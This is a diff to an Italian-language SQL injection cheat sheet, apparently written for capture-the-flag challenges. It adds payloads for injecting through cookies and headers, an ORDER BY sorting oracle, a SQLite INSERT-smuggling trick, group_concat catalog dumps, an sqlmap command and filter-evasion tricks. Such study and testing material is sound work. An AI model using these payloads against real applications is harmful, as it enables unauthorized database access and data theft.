@@ -34,6 +34,9 @@ sqlite3 -header -column "file:app.db?mode=ro" "SELECT * FROM users LIMIT 20;"
 ## 2. Test Rapidi & Auth Bypass
 
 - **Probe sintattici:** `'`, `"`, `' OR 1=1-- -`, `admin'-- -`, `1' ORDER BY 1-- -`.
+- **Non solo form/URL:** controlla anche se i **cookie** (`Cookie: session=...`) o gli header finiscono in query SQL non parametrizzate!
+- **Sorting Oracle (`ORDER BY`):** se un endpoint permette di ordinare dinamicamente (`?order=secret`) e puoi inserire righe tue (`e`, `g`), confronta dove si posiziona la riga segreta per ricostruire la flag carattere per carattere (ricerca binaria/alfabetica).
+- **Multi-query / SQLite `"`:** se lo stesso parametro finisce in una query con apici singoli (`WHERE id='$id'`) e in una `INSERT` senza apici (`VALUES ('user', $id)`), in SQLite puoi usare le doppie virgolette `"` per le stringhe (es. `1), ("user", 99) -- -' ...`).
 - **Auth Bypass classico:**
   ```sql
   ' OR '1'='1'-- -
@@ -62,9 +65,16 @@ sqlite3 -header -column "file:app.db?mode=ro" "SELECT * FROM users LIMIT 20;"
 
 | DBMS | Query catalogo tabelle / colonne |
 | :--- | :--- |
-| **SQLite** | `SELECT name, sql FROM sqlite_master WHERE type='table'` |
-| **MySQL / MariaDB** | `SELECT table_name, column_name FROM information_schema.columns WHERE table_schema=database()` |
-| **PostgreSQL** | `SELECT table_name FROM information_schema.tables WHERE table_schema='public'` |
+| **SQLite** | `SELECT group_concat(name \|\| ':' \|\| sql) FROM sqlite_master WHERE type='table'` |
+| **MySQL / MariaDB** | `SELECT group_concat(table_name, ':', column_name) FROM information_schema.columns WHERE table_schema=database()` |
+| **PostgreSQL** | `SELECT string_agg(table_name, ',') FROM information_schema.tables WHERE table_schema='public'` |
+
+> *Tip:* `group_concat(...)` estrae tutto in **una sola riga** quando la pagina stampa solo il primo risultato della query!
+
+```bash
+# Scan rapido automatizzato con sqlmap (quando ha senso su form/parametri standard)
+sqlmap -u "http://target/search?q=test" --batch --dbs
+```
 
 ---
 
@@ -103,7 +113,7 @@ while not flag.endswith("}"):
 
 - **Spazi filtrati:** usa commenti `/**/`, tab `%09`, newline `%0a`, oppure parentesi `UNION(SELECT(1),2)`.
 - **Blacklist non ricorsiva su `UNION`/`SELECT`:** usa `UNunionION`, `SEselectLECT` o case misto `UnIoN SeLeCt`.
-- **Apici filtrati:** usa hex `0x61646d696e` (MySQL) o `CHAR(97,100,109,105,110)`.
+- **Apici o `=` filtrati:** usa hex `0x61646d696e` (MySQL) o `CHAR(97,100,109,105,110)`; al posto di `=` prova `LIKE` / `GLOB` (SQLite) o `BETWEEN` / `IN (...)`.
 
 ---
 
